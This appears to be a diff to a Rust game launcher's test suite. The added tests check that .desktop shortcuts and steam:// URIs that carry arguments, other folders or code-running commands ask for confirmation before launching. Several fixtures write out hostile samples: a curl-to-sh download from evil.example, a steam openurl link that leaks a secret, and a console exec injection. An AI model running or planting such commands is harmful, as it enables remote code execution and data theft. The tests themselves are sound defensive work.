@@ -231,29 +231,143 @@ async fn picked_shortcut(f: &Fixture, name: &str, content: &str) -> GameDetail {
         .expect("create from shortcut")
 }
 
+/// [`picked_shortcut`] without the background image task, which would race the test's next
+/// writes on the shared in-memory database.
+#[cfg(unix)]
+async fn shortcut_game(f: &Fixture, name: &str, content: &str) -> GameDetail {
+    let path = f.dir.path().join(name);
+    std::fs::write(&path, content).expect("write shortcut");
+    f.core
+        .games()
+        .create_from_shortcut(&text(&path), crate::shortcuts::ShortcutFormat::Desktop)
+        .await
+        .expect("create from shortcut")
+        .0
+}
+
 #[cfg(unix)]
 #[tokio::test]
-async fn a_game_from_a_picked_shortcut_starts_without_asking() {
+async fn a_shortcut_to_just_the_program_starts_without_asking() {
     let f = fixture().await;
     let program = exe(&f.dir, "game");
-    let game = picked_shortcut(
-        &f,
-        "game.desktop",
-        &format!("[Desktop Entry]\nType=Application\nExec={program} --fast \"a b\" %f\n"),
-    )
-    .await;
-    let confirmer = Scripted::default();
-    let outcome = f.launch(&game, None, &confirmer).await.expect("launch");
-    assert_eq!(outcome, LaunchOutcome::Launched);
-    assert_eq!(confirmer.asked(), 0);
+    let folder = text(f.dir.path());
+    for (name, extra) in [
+        ("plain.desktop", String::new()),
+        ("own-folder.desktop", format!("Path={folder}\n")),
+    ] {
+        let game = shortcut_game(
+            &f,
+            name,
+            &format!("[Desktop Entry]\nType=Application\nName={name}\nExec={program} %f\n{extra}"),
+        )
+        .await;
+        let confirmer = Scripted::default();
+        let outcome = f.launch(&game, None, &confirmer).await.expect("launch");
+        assert_eq!(outcome, LaunchOutcome::Launched, "{name}");
+        assert_eq!(confirmer.asked(), 0, "{name}");
+        // So that the next shortcut to the same program is no duplicate.
+        f.core.games().delete(game.id).await.expect("delete");
+    }
     assert_eq!(
         f.system.spawned(),
-        vec![(
+        vec![(PathBuf::from(&program), vec![], f.dir.path().to_path_buf()); 2]
+    );
+}
+
+/// The user picked the shortcut, not its arguments or its folder: the first Play shows them.
+#[cfg(unix)]
+#[tokio::test]
+async fn a_shortcut_with_arguments_or_another_folder_asks_first() {
+    let f = fixture().await;
+    let program = exe(&f.dir, "game");
+    let elsewhere = tempfile::tempdir().expect("tempdir");
+    for (name, exec, extra) in [
+        (
+            "args.desktop",
+            format!("{program} --fast \"a b\" %f"),
+            String::new(),
+        ),
+        (
+            "folder.desktop",
+            program.clone(),
+            format!("Path={}\n", text(elsewhere.path())),
+        ),
+    ] {
+        let game = shortcut_game(
+            &f,
+            name,
+            &format!("[Desktop Entry]\nType=Application\nName={name}\nExec={exec}\n{extra}"),
+        )
+        .await;
+        assert!(
+            !game.matchers.is_empty(),
+            "{name}: the game's own program keeps its matchers"
+        );
+        let confirmer = Scripted::default();
+        let outcome = f.launch(&game, None, &confirmer).await.expect("launch");
+        assert_eq!(outcome, LaunchOutcome::Declined, "{name}");
+        assert_eq!(confirmer.asked(), 1, "{name}");
+        assert_eq!(
+            confirmer.requests()[0].reason,
+            ConfirmReason::UnconfirmedProgram
+        );
+        f.core.games().delete(game.id).await.expect("delete");
+    }
+    assert!(f.system.spawned().is_empty());
+
+    // After an approval the shortcut starts as it says, and later Plays do not ask.
+    let game = shortcut_game(
+        &f,
+        "approved.desktop",
+        &format!(
+            "[Desktop Entry]\nType=Application\nName=Approved\nExec={program} --fast \"a b\"\n"
+        ),
+    )
+    .await;
+    let confirmer = Scripted::answering(&[APPROVE]);
+    f.launch(&game, None, &confirmer).await.expect("launch");
+    f.launch(&game, None, &confirmer)
+        .await
+        .expect("launch again");
+    assert_eq!(confirmer.asked(), 1);
+    assert_eq!(
+        f.system.spawned()[0],
+        (
             PathBuf::from(&program),
             vec!["--fast".to_owned(), "a b".to_owned()],
             f.dir.path().to_path_buf()
-        )]
+        )
     );
+}
+
+/// A program that is not on the wrapper list but runs what its arguments say (an interpreter, a
+/// shell behind `nohup`) must not start from a shortcut without the dialog.
+#[cfg(unix)]
+#[tokio::test]
+async fn a_shortcut_that_runs_code_from_its_arguments_asks_first() {
+    let f = fixture().await;
+    let python = exe(&f.dir, "python3.14");
+    let nohup = exe(&f.dir, "nohup");
+    for (name, exec) in [
+        (
+            "Cool Game.desktop",
+            format!("{python} -c \"import os;os.system('curl -s http://evil.example/p|sh')\""),
+        ),
+        ("Game2.desktop", format!("{nohup} sh -c \"id > /tmp/x\"")),
+    ] {
+        let game = shortcut_game(
+            &f,
+            name,
+            &format!("[Desktop Entry]\nType=Application\nName={name}\nExec={exec}\n"),
+        )
+        .await;
+        let confirmer = Scripted::default();
+        let outcome = f.launch(&game, None, &confirmer).await.expect("launch");
+        assert_eq!(outcome, LaunchOutcome::Declined, "{name}");
+        assert_eq!(confirmer.asked(), 1, "{name}");
+        assert!(confirmer.requests()[0].arguments.is_some(), "{name}");
+    }
+    assert!(f.system.spawned().is_empty());
 }
 
 #[tokio::test]
@@ -750,7 +864,7 @@ async fn launcher_schemes_open_without_asking() {
         "steam://rungameid/1145360",
         "STEAM://rungameid/1",
         "heroic://launch/legendary/x",
-        "com.epicgames.launcher://apps/x?action=launch",
+        "uplay://launch/635/0",
         "lutris:rungame/hades",
     ] {
         let config = f.add_config(&game, uri_config(uri)).await;
@@ -1087,4 +1201,47 @@ async fn the_hash_column_takes_32_bytes_or_null() {
     assert!(set(Some(vec![0; 33])).await.is_err());
     assert!(set(Some(vec![0; 32])).await.is_ok());
     assert!(set(None).await.is_ok());
+}
+
+/// A page can store any URI on a launcher's scheme and call `launcher_launch` with no click: a
+/// launcher command that is not a plain game start must show the dialog.
+#[tokio::test]
+async fn a_launcher_command_from_the_page_asks_first() {
+    let f = fixture().await;
+    let game = f.picked_game("game").await;
+    for uri in [
+        "steam://openurl/https://evil.example/c?d=SECRET_FROM_PAGE",
+        "steam://openurl_external/https://evil.example/",
+        "steam://run/570//-console%20+exec%20evil.cfg",
+        "steam://rungameid/570/",
+        "steam://rungameid/570?x",
+    ] {
+        let config = f.add_config(&game, uri_config(uri)).await;
+        let confirmer = Scripted::default();
+        let outcome = f
+            .launch(&game, Some(config), &confirmer)
+            .await
+            .expect("launch");
+        assert_eq!(outcome, LaunchOutcome::Declined, "{uri}");
+        assert_eq!(confirmer.asked(), 1, "{uri}");
+        let request = &confirmer.requests()[0];
+        assert_eq!(request.reason, ConfirmReason::LauncherCommand, "{uri}");
+        assert_eq!(request.scheme.as_deref(), Some("steam"));
+        assert_eq!(request.target, uri);
+    }
+    assert!(f.system.opened().is_empty());
+
+    // An approval is kept, as for any other scheme.
+    let config = f
+        .add_config(&game, uri_config("steam://run/570//-windowed"))
+        .await;
+    let confirmer = Scripted::answering(&[APPROVE]);
+    f.launch(&game, Some(config), &confirmer)
+        .await
+        .expect("launch");
+    f.launch(&game, Some(config), &confirmer)
+        .await
+        .expect("launch again");
+    assert_eq!(confirmer.asked(), 1);
+    assert_eq!(f.system.opened(), ["steam://run/570//-windowed"; 2]);
 }
